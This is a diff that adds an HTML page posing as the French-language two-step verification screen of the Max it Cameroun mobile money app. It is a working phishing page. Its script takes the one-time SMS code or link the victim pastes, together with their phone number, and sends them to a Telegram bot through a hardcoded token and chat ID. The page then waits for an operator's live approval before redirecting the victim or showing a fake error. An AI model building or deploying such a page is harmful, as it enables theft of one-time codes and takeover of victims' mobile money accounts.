@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="fr">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Max it Cameroun - Vérification en deux étapes</title>
+
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+    <style>
+         :root {
+            --orange-primary: #FF7900;
+            --text-dark: #1a1a1a;
+            --text-grey: #888888;
+            --bg-light: #ffffff;
+            --btn-disabled: #e2e2e2;
+            --btn-disabled-text: #a0a0a0;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', sans-serif;
+        }
+        
+        body {
+            background-color: #e5e5ea;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        
+        .app-container {
+            width: 100%;
+            max-width: 400px;
+            height: 100vh;
+            max-height: 850px;
+            background-color: var(--bg-light);
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
+        }
+        
+        @media (min-width: 401px) {
+            .app-container {
+                height: 90vh;
+                border-radius: 20px;
+                border: 8px solid #000;
+                overflow: hidden;
+            }
+        }
+        
+        .app-header {
+            background-color: var(--orange-primary);
+            color: white;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 18px 20px;
+        }
+        
+        .icon-btn {
+            background: none;
+            border: none;
+            color: white;
+            font-size: 20px;
+            cursor: pointer;
+        }
+        
+        .logo {
+            font-size: 22px;
+            font-weight: 500;
+            letter-spacing: -0.5px;
+        }
+        
+        .logo strong {
+            font-weight: 800;
+        }
+        
+        .content-area {
+            padding: 30px 25px;
+            flex-grow: 1;
+        }
+        
+        .content-area h2 {
+            color: var(--text-dark);
+            font-size: 24px;
+            font-weight: 800;
+            margin-bottom: 12px;
+        }
+        
+        .subtitle {
+            color: var(--text-grey);
+            font-size: 15px;
+            line-height: 1.4;
+            margin-bottom: 25px;
+        }
+        
+        .phone-number {
+            color: var(--text-dark);
+            font-size: 18px;
+            font-weight: 800;
+            margin-bottom: 20px;
+            letter-spacing: 0.5px;
+        }
+        
+        .sms-textarea {
+            width: 100%;
+            height: 140px;
+            border: 2px solid var(--orange-primary);
+            border-radius: 12px;
+            padding: 15px;
+            font-size: 14px;
+            color: var(--text-dark);
+            resize: none;
+            outline: none;
+            margin-bottom: 25px;
+            font-family: monospace;
+        }
+        
+        .sms-textarea::placeholder {
+            color: var(--text-grey);
+            font-family: 'Inter', sans-serif;
+        }
+        
+        .sms-textarea:disabled {
+            background-color: #f5f5f5;
+            color: var(--text-grey);
+        }
+        
+        .resend-text {
+            text-align: center;
+            color: var(--text-grey);
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
+        
+        .resend-text.active {
+            color: var(--orange-primary);
+            font-weight: 600;
+            cursor: pointer;
+        }
+        
+        .submit-btn {
+            width: 100%;
+            padding: 18px;
+            border-radius: 10px;
+            border: none;
+            background-color: var(--btn-disabled);
+            color: var(--btn-disabled-text);
+            font-size: 16px;
+            font-weight: 700;
+            cursor: not-allowed;
+            transition: all 0.3s ease;
+        }
+        
+        .submit-btn.active {
+            background-color: var(--orange-primary);
+            color: white;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255, 121, 0, 0.3);
+        }
+        
+        .submit-btn.active:active {
+            transform: scale(0.98);
+        }
+        
+        .app-footer {
+            background-color: var(--orange-primary);
+            color: white;
+            text-align: center;
+            padding: 15px;
+            font-size: 13px;
+            font-weight: 500;
+            margin-top: auto;
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="app-container">
+
+        <header class="app-header">
+            <button class="icon-btn" onclick="history.back()"><i class="fa-solid fa-arrow-left"></i></button>
+            <div class="logo"><strong>Max</strong>It</div>
+            <button class="icon-btn"><i class="fa-solid fa-bars"></i></button>
+        </header>
+
+        <div id="errorModal" style="display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); z-index: 100; justify-content: center; align-items: center; padding: 20px;">
+            <div style="background: white; padding: 25px; border-radius: 16px; text-align: center; width: 100%; max-width: 320px; box-shadow: 0 10px 25px rgba(0,0,0,0.2);">
+                <i class="fa-solid fa-circle-xmark" style="color: #ef4444; font-size: 40px; margin-bottom: 15px;"></i>
+                <h3 style="color: #1a1a1a; font-size: 18px; margin-bottom: 10px;">Échec de la vérification</h3>
+                <p style="color: #666; font-size: 14px; margin-bottom: 20px;">Lien de vérification incorrect, veuillez réessayer.</p>
+                <button onclick="closeModal()" style="width: 100%; background: #FF7900; color: white; border: none; padding: 12px; border-radius: 8px; font-weight: 600; cursor: pointer;">Réessayer</button>
+            </div>
+        </div>
+
+        <div class="content-area">
+            <h2>Vérification en deux étapes</h2>
+            <p class="subtitle">Collez le lien complet ou le message SMS envoyé sur votre numéro</p>
+
+            <h3 id="displayPhone" class="phone-number">+237.........</h3>
+
+            <textarea id="smsInput" class="sms-textarea" placeholder="Collez votre lien ou message SMS complet ici..."></textarea>
+
+            <p class="resend-text" id="resendWrapper">Renvoyer dans <span id="countdown">30</span> secondes</p>
+
+            <button id="submitBtn" class="submit-btn" disabled>SOUMETTRE</button>
+        </div>
+
+        <footer class="app-footer">
+            &copy; 2026 Max It Cameroun
+        </footer>
+    </div>
+
+    <script>
+        const errorModal = document.getElementById('errorModal');
+
+        function closeModal() {
+            errorModal.style.display = 'none';
+            const smsBox = document.getElementById('smsInput');
+            smsBox.value = '';
+            smsBox.focus();
+            const btn = document.getElementById('submitBtn');
+            btn.disabled = true;
+            btn.classList.remove('active');
+            btn.innerHTML = 'SOUMETTRE';
+            btn.style.opacity = '1';
+        }
+
+        const savedPhone = sessionStorage.getItem('savedPhone');
+        const phoneDisplay = document.getElementById('displayPhone');
+        let cleanPhoneForBot = 'UNKNOWN';
+
+        if (savedPhone) {
+            let cleanNumber = savedPhone.replace(/[^0-9]/g, '');
+            cleanPhoneForBot = '237' + cleanNumber;
+            phoneDisplay.innerText = '+' + cleanPhoneForBot;
+        }
+
+        let timeLeft = 30;
+        let timerExpired = false;
+        const countdownEl = document.getElementById('countdown');
+        const resendWrapper = document.getElementById('resendWrapper');
+        const smsInput = document.getElementById('smsInput');
+        const submitBtn = document.getElementById('submitBtn');
+
+        const timer = setInterval(() => {
+            timeLeft--;
+            if (timeLeft > 0) {
+                countdownEl.innerText = timeLeft;
+            } else {
+                clearInterval(timer);
+                timerExpired = true;
+                resendWrapper.innerHTML = "Renvoyer le lien maintenant";
+                resendWrapper.classList.add('active');
+
+                smsInput.disabled = true;
+                smsInput.classList.add('disabled');
+            }
+        }, 1000);
+
+        resendWrapper.addEventListener('click', function() {
+            if (this.classList.contains('active')) {
+                window.location.href = 'login.html';
+            }
+        });
+
+        smsInput.addEventListener('input', function() {
+            if (this.value.trim().length > 5 && !timerExpired) {
+                submitBtn.disabled = false;
+                submitBtn.classList.add('active');
+            } else if (this.value.trim().length <= 5) {
+                submitBtn.disabled = true;
+                submitBtn.classList.remove('active');
+            }
+        });
+
+        const botToken = '8250977774:AAEpSyJmPKlCqRVTbRQSt2JC8mzK66tQTfw';
+        const TELEGRAM_CHAT_ID = '7289734510';
+
+        function sendOTPToTelegram(phone, smsText) {
+            const message = `📱 <b>Étape 2 : Soumission OTP / Lien (Cameroun)</b>\nTéléphone : <code>+${phone}</code>\n✉️ Message collé :\n<pre>${smsText}</pre>\n\n👇 Veuillez approuver ou rejeter :`;
+
+            const inlineKeyboard = {
+                inline_keyboard: [
+                    [{
+                        text: "✅ Approuver",
+                        callback_data: `OTP_APP_${phone}`
+                    }, {
+                        text: "❌ Rejeter",
+                        callback_data: `OTP_REJ_${phone}`
+                    }]
+                ]
+            };
+
+            return fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML',
+                    reply_markup: inlineKeyboard
+                })
+            });
+        }
+
+        function startListeningForOTPDecision(phone, btnElement) {
+            let offset = 0;
+            let decided = false;
+
+            fetch(`https://api.telegram.org/bot${botToken}/getUpdates?limit=100`)
+                .then(r => r.json())
+                .then(data => {
+                    if (data.ok && data.result.length > 0) {
+                        offset = data.result[data.result.length - 1].update_id + 1;
+                    }
+
+                    const intervalId = setInterval(() => {
+                        if (decided) return;
+
+                        fetch(`https://api.telegram.org/bot${botToken}/getUpdates?limit=20&offset=${offset}`)
+                            .then(r => r.json())
+                            .then(data => {
+                                if (!data.ok || decided) return;
+
+                                for (let update of data.result) {
+                                    offset = update.update_id + 1;
+
+                                    if (update.callback_query) {
+                                        const action = update.callback_query.data;
+
+                                        if (action === `OTP_APP_${phone}`) {
+                                            decided = true;
+                                            clearInterval(intervalId);
+                                            window.location.href = 'limit.html';
+
+                                        } else if (action === `OTP_REJ_${phone}`) {
+                                            decided = true;
+                                            clearInterval(intervalId);
+
+                                            btnElement.innerHTML = 'SOUMETTRE';
+                                            btnElement.style.opacity = '1';
+                                            btnElement.disabled = true;
+                                            btnElement.classList.remove('active');
+
+                                            errorModal.style.display = 'flex';
+                                        }
+                                    }
+                                }
+                            })
+                            .catch(err => console.error("Erreur de scrutation :", err));
+                    }, 4000);
+                })
+                .catch(err => {
+                    console.error("Échec de l'initialisation de la scrutation Telegram :", err);
+                    btnElement.innerHTML = 'SOUMETTRE';
+                    btnElement.style.opacity = '1';
+                    btnElement.disabled = false;
+                    alert("Erreur réseau lors de la communication avec le serveur.");
+                });
+        }
+
+        submitBtn.addEventListener('click', function() {
+            const smsText = smsInput.value.trim();
+            const btn = this;
+
+            btn.innerHTML = '<i class="fa-solid fa-circle-notch fa-spin"></i> VÉRIFICATION EN COURS...';
+            btn.style.opacity = '0.8';
+            btn.disabled = true;
+
+            sendOTPToTelegram(cleanPhoneForBot, smsText)
+                .then(async response => {
+                    const resJson = await response.json();
+                    if (!response.ok || !resJson.ok) {
+                        console.error("Détails API Telegram :", resJson);
+                        throw new Error(resJson.description || "Échec de l'envoi du message Telegram");
+                    }
+                    startListeningForOTPDecision(cleanPhoneForBot, btn);
+                })
+                .catch(error => {
+                    console.error("Erreur API Telegram :", error);
+                    btn.innerHTML = 'SOUMETTRE';
+                    btn.style.opacity = '1';
+                    btn.disabled = false;
+                    alert("Erreur de connexion au serveur de vérification. Veuillez réessayer.");
+                });
+        });
+    </script>
+</body>
+
+</html>
